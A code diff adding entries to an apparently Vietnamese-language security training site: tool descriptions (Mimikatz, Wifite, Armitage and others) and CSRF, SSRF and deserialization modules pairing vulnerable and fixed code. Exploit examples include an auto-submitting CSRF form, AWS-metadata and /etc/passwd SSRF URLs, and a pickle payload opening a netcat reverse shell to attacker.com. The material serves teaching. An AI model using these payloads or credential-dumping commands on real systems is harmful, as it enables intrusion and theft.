@@ -157,6 +157,46 @@ theHarvester -d target.com -b all
 # Search specific source
 theHarvester -d target.com -b google -l 500`,
   },
+  {
+    name: 'Recon-ng',
+    category: 'Information Gathering',
+    description: 'Framework trinh sát web toàn diện (Web Reconnaissance framework) viết bằng Python. Có cấu trúc tương tự Metasploit, thu thập dữ liệu từ các nguồn mở (OSINT).',
+    usage: 'recon-ng',
+    flags: [
+      { flag: 'modules search', desc: 'Tìm kiếm module' },
+      { flag: 'modules load', desc: 'Tải module' },
+      { flag: 'options set', desc: 'Thiết lập tham số cho module' },
+      { flag: 'run', desc: 'Chạy module' },
+    ],
+    example: `# Khởi động Recon-ng
+recon-ng
+
+# Tìm kiếm các module liên quan đến domain
+[recon-ng][default] > modules search domain
+
+# Sử dụng module hackertarget
+[recon-ng][default] > modules load recon/domains-hosts/hackertarget
+[recon-ng][default][hackertarget] > options set SOURCE target.com
+[recon-ng][default][hackertarget] > run`,
+  },
+  {
+    name: 'Amass',
+    category: 'Information Gathering',
+    description: 'Công cụ ánh xạ mạng (Network mapping) và thu thập tài sản đối ngoại (external asset discovery) chuyên sâu sử dụng OSINT.',
+    usage: 'amass enum [options] -d [domain]',
+    flags: [
+      { flag: 'enum', desc: 'Thực hiện quá trình thu thập thông tin' },
+      { flag: '-d', desc: 'Domain mục tiêu' },
+      { flag: '-active', desc: 'Kích hoạt phương pháp active methods' },
+      { flag: '-src', desc: 'Hiển thị nguồn dữ liệu' },
+      { flag: '-ip', desc: 'Hiển thị địa chỉ IP' },
+    ],
+    example: `# Thu thập subdomain cơ bản
+amass enum -d target.com
+
+# Thu thập chi tiết với các phương pháp active
+amass enum -active -d target.com -src -ip`,
+  },
   // === VULNERABILITY ANALYSIS ===
   {
     name: 'SQLMap',
@@ -209,6 +249,44 @@ wpscan --url http://target.com -e vp,vt,u
 
 # Brute-force login
 wpscan --url http://target.com --passwords rockyou.txt --usernames admin`,
+  },
+  {
+    name: 'OpenVAS',
+    category: 'Vulnerability Analysis',
+    description: 'Trình quét lỗ hổng mạng toàn diện (Network vulnerability scanner). Là phiên bản mã nguồn mở, cung cấp Greenbone Security Assistant (GUI).',
+    usage: 'Truy cập qua Web GUI (thường là https://localhost:9392)',
+    flags: [
+      { flag: 'Full and fast', desc: 'Profile quét tiêu chuẩn và nhanh gọn' },
+      { flag: 'Full and very deep', desc: 'Profile quét chi tiết nhưng chậm' },
+      { flag: 'Discovery', desc: 'Chỉ khám phá các thiết bị mạng' },
+    ],
+    example: `# Khởi động dịch vụ OpenVAS
+gvm-start
+
+# Đăng nhập vào trình duyệt
+Truy cập: https://localhost:9392
+1. Tạo Target (Mục tiêu)
+2. Tạo Task (Nhiệm vụ) liên kết với Target
+3. Nhấn Play để bắt đầu quét`,
+  },
+  {
+    name: 'Nessus',
+    category: 'Vulnerability Analysis',
+    description: 'Một trong những công cụ quét lỗ hổng phổ biến nhất (phiên bản thương mại/Essentials). Phát hiện lỗ hổng, cấu hình sai và malware.',
+    usage: 'Truy cập qua Web GUI (thường là https://localhost:8834)',
+    flags: [
+      { flag: 'Basic Network Scan', desc: 'Quét mạng toàn diện cơ bản' },
+      { flag: 'Advanced Scan', desc: 'Tùy chỉnh mục tiêu quét sâu' },
+      { flag: 'Web Application Tests', desc: 'Kiểm tra lỗi ứng dụng web' },
+    ],
+    example: `# Khởi động dịch vụ Nessus
+systemctl start nessusd
+
+# Đăng nhập vào trình duyệt
+Truy cập: https://localhost:8834
+1. Chọn New Scan -> Basic Network Scan
+2. Nhập IP mục tiêu
+3. Lưu và Lauch (Khởi chạy)`,
   },
   // === WEB APPLICATION ANALYSIS ===
   {
@@ -316,6 +394,27 @@ beef-xss
 3. Commands → Social Engineering → Fake Login
 4. Commands → Network → Port Scanner`,
   },
+  {
+    name: 'Armitage',
+    category: 'Exploitation',
+    description: 'Giao diện đồ họa (GUI) cho Metasploit Framework. Hỗ trợ làm việc nhóm, quản lý mục tiêu trực quan và sử dụng các tính năng tự động hóa khai thác (Hail Mary).',
+    usage: 'armitage',
+    flags: [
+      { flag: 'Nmap Scan', desc: 'Quét tự động qua MSF' },
+      { flag: 'Find Attacks', desc: 'Đề xuất các module khai thác phù hợp' },
+      { flag: 'Hail Mary', desc: 'Auto-exploit (ném hết các exploit vào mục tiêu)' },
+    ],
+    example: `# Khởi động PostgreSQL trước
+systemctl start postgresql
+
+# Khởi chạy Armitage
+armitage
+
+# Trên giao diện:
+1. Hosts -> Nmap Scan -> Intense Scan
+2. Attacks -> Find Attacks
+3. Chuột phải vào mục tiêu -> Attack -> Chọn exploit`,
+  },
   // === PASSWORD ATTACKS ===
   {
     name: 'Hydra',
@@ -388,6 +487,22 @@ hashcat -m 0 -a 3 hash.txt ?a?a?a?a?a?a
 
 # Rule-based attack
 hashcat -m 0 -a 0 hash.txt rockyou.txt -r rules/best64.rule`,
+  },
+  {
+    name: 'Crunch',
+    category: 'Password Attacks',
+    description: 'Trình tạo wordlist (từ điển) dựa trên các tiêu chí (độ dài, ký tự cụ thể, mẫu). Rất hữu ích khi kết hợp với Hydra, Hashcat hoặc John.',
+    usage: 'crunch <min-len> <max-len> [charset] [options]',
+    flags: [
+      { flag: '-t', desc: 'Chỉ định pattern (@ cho chữ thường, , cho viết hoa, % số, ^ ký tự đặc biệt)' },
+      { flag: '-o', desc: 'Ghi ra file' },
+      { flag: '-z', desc: 'Nén file output (gzip, bzip2)' },
+    ],
+    example: `# Tạo từ điển từ 4 đến 8 ký tự, chỉ dùng số
+crunch 4 8 0123456789 -o numbers.txt
+
+# Tạo từ điển với pattern "admin202X" (X là số)
+crunch 9 9 -t admin202% -o years.txt`,
   },
   // === SNIFFING & SPOOFING ===
   {
@@ -480,6 +595,26 @@ chisel client attacker_ip:8000 R:9999:127.0.0.1:80
 # Server: chisel server -p 8000 --reverse
 # Client: chisel client attacker_ip:8000 R:socks`,
   },
+  {
+    name: 'Mimikatz',
+    category: 'Post Exploitation',
+    description: 'Công cụ hàng đầu để trích xuất plaintext passwords, hashes, PIN code và kerberos tickets từ bộ nhớ hệ thống Windows (LSASS).',
+    usage: 'Chạy trực tiếp trên Windows hoặc qua Meterpreter',
+    flags: [
+      { flag: 'privilege::debug', desc: 'Xin quyền debug system' },
+      { flag: 'sekurlsa::logonpasswords', desc: 'Trích xuất password và hash từ bộ nhớ' },
+      { flag: 'lsadump::sam', desc: 'Dump NTLM hash từ file SAM' },
+      { flag: 'sekurlsa::pth', desc: 'Pass the Hash attack' },
+    ],
+    example: `# Từ phiên Meterpreter (khi đã lấy được shell Windows)
+meterpreter > load kiwi
+meterpreter > creds_all
+
+# Hoặc chạy lệnh mimikatz trực tiếp
+meterpreter > execute -f mimikatz.exe -i
+mimikatz # privilege::debug
+mimikatz # sekurlsa::logonpasswords`,
+  },
   // === WIRELESS ATTACKS ===
   {
     name: 'Aircrack-ng',
@@ -506,6 +641,78 @@ aireplay-ng -0 5 -a AA:BB:CC:DD:EE:FF wlan0mon
 
 # 5. Crack WPA handshake
 aircrack-ng -w /usr/share/wordlists/rockyou.txt capture-01.cap`,
+  },
+  {
+    name: 'Wifite',
+    category: 'Wireless Attacks',
+    description: 'Công cụ tự động hóa việc tấn công mạng không dây (WiFi). Tự động chạy tất cả các cuộc tấn công (WEP, WPA, WPS) có thể.',
+    usage: 'wifite [options]',
+    flags: [
+      { flag: '--kill', desc: 'Tự động kill các process gây rối' },
+      { flag: '-i', desc: 'Chỉ định interface' },
+      { flag: '--wpa', desc: 'Chỉ tấn công WPA networks' },
+      { flag: '--wps', desc: 'Chỉ tấn công WPS (Pixie Dust)' },
+    ],
+    example: `# Chạy Wifite cơ bản (tự động mọi thứ)
+wifite --kill
+
+# Chỉ nhắm vào mạng WPA
+wifite --wpa --kill`,
+  },
+  // === REVERSE ENGINEERING & FORENSICS ===
+  {
+    name: 'Ghidra',
+    category: 'Reverse Engineering & Forensics',
+    description: 'Framework dịch ngược mã nguồn (SRE) mạnh mẽ, mã nguồn mở, do NSA phát triển. Phân tích mã nguồn nhị phân (binaries).',
+    usage: 'ghidra',
+    flags: [
+      { flag: 'GUI', desc: 'Chạy giao diện đồ họa chính' },
+    ],
+    example: `# Khởi động Ghidra
+ghidra
+
+# Dịch ngược file:
+1. Tạo Project mới (File -> New Project)
+2. Import file nhị phân (File -> Import File)
+3. Nhấp đúp vào file để mở CodeBrowser
+4. Chạy Analysis tự động
+5. Xem Decompiled C code ở cửa sổ bên phải`,
+  },
+  {
+    name: 'Autopsy',
+    category: 'Reverse Engineering & Forensics',
+    description: 'Nền tảng điều tra số (Digital Forensics) dựa trên GUI. Phân tích disk images, khôi phục file đã xóa, trích xuất lịch sử duyệt web...',
+    usage: 'autopsy',
+    flags: [
+      { flag: 'Core', desc: 'Sử dụng localhost web server' },
+    ],
+    example: `# Khởi động Autopsy server
+autopsy
+
+# Dịch vụ sẽ chạy ở: http://localhost:9999/autopsy
+1. Mở link trên trình duyệt
+2. Tạo New Case
+3. Add Host -> Add Image (đường dẫn tới file .dd hoặc .img)
+4. Analyze data (khôi phục file, tìm kiếm keyword...)`,
+  },
+  {
+    name: 'Binwalk',
+    category: 'Reverse Engineering & Forensics',
+    description: 'Công cụ nhanh gọn dùng để phân tích, dịch ngược, và giải nén firmware images.',
+    usage: 'binwalk [options] <file>',
+    flags: [
+      { flag: '-e', desc: 'Tự động giải nén (Extract) các file tìm thấy' },
+      { flag: '-M', desc: 'Đệ quy quét file đã giải nén' },
+      { flag: '-E', desc: 'Tính Entropy (Tìm vùng bị mã hóa/nén cực mạnh)' },
+    ],
+    example: `# Phân tích file firmware cơ bản
+binwalk firmware.bin
+
+# Tự động giải nén toàn bộ thành phần
+binwalk -e firmware.bin
+
+# Quét và hiển thị đồ thị entropy
+binwalk -E firmware.bin`,
   },
 ];
 
@@ -1904,6 +2111,297 @@ AddType application/x-httpd-php .jpg
     references: [
       { title: 'OWASP File Upload', url: 'https://owasp.org/www-community/vulnerabilities/Unrestricted_File_Upload' },
       { title: 'HackTricks - File Upload', url: 'https://book.hacktricks.xyz/pentesting-web/file-upload' },
+    ],
+  },
+  // === 11. CSRF ===
+  {
+    id: 'csrf',
+    title: 'Cross-Site Request Forgery (CSRF)',
+    icon: '🎭',
+    category: 'Broken Access Control',
+    severity: 'Medium',
+    owaspRef: 'A01:2021 - Broken Access Control',
+    description: 'CSRF ép buộc người dùng đang đăng nhập thực hiện các hành động không mong muốn trên ứng dụng web mà họ mạo danh (ví dụ: đổi mật khẩu, chuyển tiền).',
+    howItWorks: `1. Nạn nhân đăng nhập vào ngân hàng (bank.com).
+2. Trình duyệt lưu session cookie của bank.com.
+3. Attacker lừa nạn nhân truy cập một trang web độc hại (attacker.com).
+4. Trang web độc hại có chứa một request ẩn gửi tới bank.com/transfer?amount=1000.
+5. Trình duyệt tự động đính kèm session cookie của victim vào request.
+6. Ngân hàng xác thực request thành công vì có cookie hợp lệ.`,
+    impact: [
+      'Thay đổi email/password của tài khoản',
+      'Thực hiện giao dịch tài chính trái phép',
+      'Thay đổi cấu hình hệ thống (nếu là admin)',
+      'Mua hàng, gửi tin nhắn tự động',
+    ],
+    prevention: [
+      'Sử dụng Anti-CSRF Tokens cho các request thay đổi trạng thái',
+      'Cấu hình thuộc tính SameSite cho Cookies (Strict hoặc Lax)',
+      'Yêu cầu xác thực lại (re-authentication) cho các thao tác nhạy cảm',
+      'Kiểm tra Origin / Referer HTTP headers',
+    ],
+    examples: [
+      {
+        title: 'Chuyển tiền tự động',
+        vulnerableCode: `@app.route('/transfer', methods=['GET'])
+def transfer():
+    # ❌ VULNERABLE: Dùng GET method và không có CSRF token
+    amount = request.args.get('amount')
+    to_user = request.args.get('to_user')
+    if 'user_id' in session:
+        db.execute("UPDATE accounts SET balance = balance - ? WHERE user_id = ?", (amount, session['user_id']))
+        return "Transfer successful!"`,
+        secureCode: `@app.route('/transfer', methods=['POST'])
+@csrf.exempt # Ví dụ framework tự xử lý CSRF
+def transfer():
+    # ✅ SECURE: Dùng POST, kiểm tra CSRF token
+    if not validate_csrf_token(request.form.get('csrf_token')):
+        return "Invalid token", 403
+    amount = request.form['amount']
+    # Thực hiện chuyển tiền...`,
+        explanation: 'Sử dụng method POST thay vì GET, thêm tham số ẩn chứa Anti-CSRF Token độc nhất mà attacker không thể đoán được.',
+        exploitExample: `# Mã HTML nhúng trên trang của attacker
+<form action="http://bank.com/transfer" method="POST" id="csrf-form">
+  <input type="hidden" name="to_user" value="attacker">
+  <input type="hidden" name="amount" value="1000000">
+</form>
+<script>
+  // Tự động submit form khi nạn nhân mở trang
+  document.getElementById('csrf-form').submit();
+</script>`,
+      },
+    ],
+    relatedTools: ['Burp Suite', 'OWASP ZAP', 'CSRFTester'],
+    labs: [
+      {
+        id: 'csrf-lab-1',
+        title: 'Lab 1: Basic CSRF',
+        difficulty: 'Beginner',
+        category: 'CSRF',
+        description: 'Bạn là attacker, hãy tạo một trang HTML bắt nạn nhân tự động thay đổi Email của họ thành email của bạn.',
+        objective: 'Chiếm quyền tài khoản bằng CSRF.',
+        hints: [
+          'Tìm URL form đổi email.',
+          'Tạo một local HTML file (.html).',
+          'Tạo <form> POST ẩn với JS tự động submit.',
+        ],
+        solution: `Tạo file exploit.html:
+<html>
+  <body>
+    <form action="http://target.com/update-email" method="POST" id="x">
+      <input type="hidden" name="email" value="hacker@evil.com" />
+    </form>
+    <script>document.getElementById('x').submit();</script>
+  </body>
+</html>
+Gửi file này cho nạn nhân đang đăng nhập.`,
+        tools: ['Text Editor', 'Browser'],
+        steps: [
+          'Phân tích request đổi email bằng Burp.',
+          'Viết HTML form khai thác.',
+          'Kích hoạt form để tự động khai thác nạn nhân.',
+        ],
+      },
+    ],
+    references: [
+      { title: 'OWASP CSRF', url: 'https://owasp.org/www-community/attacks/csrf' },
+    ],
+  },
+  // === 12. SSRF ===
+  {
+    id: 'ssrf',
+    title: 'Server-Side Request Forgery (SSRF)',
+    icon: '🌐',
+    category: 'Injection',
+    severity: 'High',
+    owaspRef: 'A10:2021 - SSRF',
+    description: 'Lỗ hổng SSRF cho phép attacker lạm dụng chức năng của server để đọc/cập nhật tài nguyên nội bộ. Attacker có thể gửi request giả mạo từ chính server bị lỗi.',
+    howItWorks: `Ứng dụng cho phép người dùng nhập một URL để server fetch dữ liệu (ví dụ: tải ảnh avatar từ URL, gọi webhook). Nếu thiếu kiểm tra bảo mật, attacker có thể thay thế URL bằng:
+- Địa chỉ IP nội bộ (localhost/127.0.0.1)
+- Địa chỉ cloud metadata (169.254.169.254)
+- Port scan các dịch vụ ẩn từ bên trong server.`,
+    impact: [
+      'Quét cổng (Port scanning) mạng nội bộ',
+      'Đọc các tệp tin hệ thống cục bộ (file:///)',
+      'Truy cập Cloud Instance Metadata để lấy thông tin xác thực AWS/GCP',
+      'Bypass tường lửa (Firewalls/WAFs)',
+      'Remote Code Execution (qua khai thác dịch vụ nội bộ như Redis/Memcached)',
+    ],
+    prevention: [
+      'Whitelist các domain hợp lệ (Allowlist).',
+      'Không tin cậy input URL, validate IP không thuộc dải mạng nội bộ.',
+      'Vô hiệu hóa các giao thức nguy hiểm (file://, dict://, gopher://).',
+      'Chặn server truy cập trực tiếp ra ngoài Internet nếu không cần thiết.',
+    ],
+    examples: [
+      {
+        title: 'Cloud Metadata Theft',
+        vulnerableCode: `@app.route('/fetch_image')
+def fetch_image():
+    # ❌ VULNERABLE: Lấy URL bất kỳ và fetch
+    url = request.args.get('url')
+    response = requests.get(url)
+    return response.content`,
+        secureCode: `from urllib.parse import urlparse
+import socket
+
+@app.route('/fetch_image')
+def fetch_image():
+    url = request.args.get('url')
+    parsed = urlparse(url)
+    
+    # ✅ SECURE: Kiểm tra scheme và private IP
+    if parsed.scheme not in ['http', 'https']:
+        return "Invalid scheme", 400
+        
+    try:
+        ip = socket.gethostbyname(parsed.hostname)
+        if ip.startswith('127.') or ip.startswith('10.') or ip.startswith('169.254.'):
+            return "Local network access blocked", 403
+    except:
+        pass
+        
+    response = requests.get(url)
+    return response.content`,
+        explanation: 'Kiểm tra Protocol (chỉ http/https) và phân giải DNS để cấm truy cập các dải IP nội bộ và IP Cloud Metadata (169.254.x.x).',
+        exploitExample: `# Khai thác AWS Metadata (lấy AWS Keys)
+http://target.com/fetch_image?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/admin
+
+# Quét cổng MySQL nội bộ
+http://target.com/fetch_image?url=http://localhost:3306
+
+# Đọc file /etc/passwd (Nếu hỗ trợ curl lib)
+http://target.com/fetch_image?url=file:///etc/passwd`,
+      },
+    ],
+    relatedTools: ['Burp Suite', 'Gopherus', 'ffuf'],
+    labs: [
+      {
+        id: 'ssrf-lab-1',
+        title: 'Lab 1: AWS Metadata SSRF',
+        difficulty: 'Advanced',
+        category: 'SSRF',
+        description: 'Khai thác lỗ hổng SSRF trong tính năng "Check Website Status" để đánh cắp AWS IAM credentials.',
+        objective: 'Đọc secret_access_key từ Cloud Metadata API.',
+        hints: [
+          'Thử truy cập AWS Metadata Endpoint: http://169.254.169.254/',
+          'Dùng thư mục: latest/meta-data/iam/security-credentials/',
+        ],
+        solution: `Nhập vào Form URL cần check:
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+
+Nếu role hiển thị là "ec2-role":
+Truy cập tiếp:
+http://169.254.169.254/latest/meta-data/iam/security-credentials/ec2-role`,
+        tools: ['Browser', 'Burp Suite'],
+        steps: [
+          'Tìm tính năng lấy nội dung từ URL.',
+          'Gửi request đến localhost port thư viện (22, 80).',
+          'Khai thác Cloud Metadata endpoint.',
+        ],
+      },
+    ],
+    references: [
+      { title: 'OWASP SSRF', url: 'https://owasp.org/www-community/attacks/Server_Side_Request_Forgery' },
+      { title: 'HackTricks - SSRF', url: 'https://book.hacktricks.xyz/pentesting-web/ssrf-server-side-request-forgery' },
+    ],
+  },
+  // === 13. INSECURE DESERIALIZATION ===
+  {
+    id: 'deserialization',
+    title: 'Insecure Deserialization',
+    icon: '📦',
+    category: 'Vulnerable Components',
+    severity: 'Critical',
+    owaspRef: 'A08:2021 - Software & Data Integrity Failures',
+    description: 'Lỗ hổng Deserialization xảy ra khi dữ liệu người dùng cung cấp được deserialize (giải nén từ dạng object) một cách không an toàn. Điều này dẫn đến chèn code, thay đổi logic thay vì dữ liệu.',
+    howItWorks: `Serialization là chuyển đổi object (như object trong Java/Python/PHP) thành một chuỗi byte để lưu trữ hoặc truyền tải. Deserialization là quá trình ngược lại. 
+Nếu ứng dụng Deserialization một luồng byte mà không kiểm tra độ tin cậy từ người dùng, attacker có thể gửi cấu trúc dữ liệu bị thao túng. Code từ cấu trúc đó có thể được tự động thực thi bởi các "magic methods" hoặc "gadget chains" của ngôn ngữ.`,
+    impact: [
+      'Remote Code Execution (Phố biến nhất - RCE)',
+      'Thay đổi quyền hạn (Ví dụ đổi role=user thành role=admin)',
+      'Tấn công Từ chối Dịch vụ (DOS) do khai báo object khổng lồ',
+      'Đọc/Ghi file tùy ý.',
+    ],
+    prevention: [
+      'Tránh deserialize luồng dữ liệu không tin cậy nếu có thể.',
+      'Sử dụng các định dạng data an toàn như JSON, XML thay cho Native Serialization.',
+      'Mã hóa hoặc ký điện tử (HMAC/JWT) serialized data.',
+      'Áp dụng Strict Type Validation trước khi giải mã.',
+    ],
+    examples: [
+      {
+        title: 'PHP Object Injection',
+        vulnerableCode: `<?php
+// ❌ VULNERABLE: Sử dụng hàm unserialize() với cookie từ người dùng
+class User {
+    public $username;
+    public $role;
+}
+
+if(isset($_COOKIE['session'])) {
+    $user = unserialize(base64_decode($_COOKIE['session']));
+    if($user->role === 'admin') {
+        echo "Welcome Admin!";
+    }
+}
+?>`,
+        secureCode: `<?php
+// ✅ SECURE: Sử dụng JSON thay vì native serialization
+if(isset($_COOKIE['session'])) {
+    $data = json_decode(base64_decode($_COOKIE['session']), true);
+    if(isset($data['role']) && $data['role'] === 'admin') {
+         // Lưu ý: Vẫn cần JWT/HMAC để chống giả mạo cookie JSON, 
+         // nhưng JSON an toàn với lỗi Deserialization
+    }
+}
+?>`,
+        explanation: 'JSON không chứa các class constructors. Native Serialization chứa class definitions và có thể lạm dụng các hàm hủy (destructor __destruct) để chạy lệnh hệ thống.',
+        exploitExample: `# Payload Base64 của PHP Object (thay đổi 'user' thành 'admin'):
+O:4:"User":2:{s:8:"username";s:4:"test";s:4:"role";s:5:"admin";}
+
+# Trong payload bị khai thác (Kích hoạt Object Injection có chứa Log class):
+O:3:"Log":1:{s:8:"filename";s:9:"shell.php";}
+// Nó sẽ tạo ra file shell.php thông qua constructor của class Log trên hệ thống.`,
+      },
+    ],
+    relatedTools: ['ysoserial', 'PHPGGC', 'Burp Suite'],
+    labs: [
+      {
+        id: 'deserialization-lab-1',
+        title: 'Lab 1: Python Pickle RCE',
+        difficulty: 'Expert',
+        category: 'Insecure Deserialization',
+        description: 'Ứng dụng Flask sử dụng thư viện Pickle của Python để lưu session.',
+        objective: 'Tạo một payload Pickle Base64 để chạy lệnh (RCE) trên server.',
+        hints: [
+          'Pickle Python hỗ trợ phương thức __reduce__ chuyên để chạy lệnh (os.system).',
+          'Tạo script Python ở máy ngoài để dump payload chứa os.system.',
+          'Gửi payload đó qua cookie/session.',
+        ],
+        solution: `Tạo payload bằng Python:
+import pickle
+import base64
+import os
+
+class Exploit:
+    def __reduce__(self):
+        return (os.system, ('nc attacker.com 4444 -e /bin/sh',))
+
+payload = base64.b64encode(pickle.dumps(Exploit()))
+print(payload)
+
+Gán payload này thay cho cookie hiện tại.`,
+        tools: ['Python', 'Burp Suite'],
+        steps: [
+          'Nhận dạng ứng dụng sử dụng Pickle base64 (ví dụ prefix gASV).',
+          'Viết script compile payload chứa reverse shell.',
+          'Gửi payload vào ứng dụng.',
+        ],
+      },
+    ],
+    references: [
+      { title: 'OWASP Deserialization', url: 'https://owasp.org/www-community/vulnerabilities/Deserialization_of_untrusted_data' },
     ],
   },
 ];
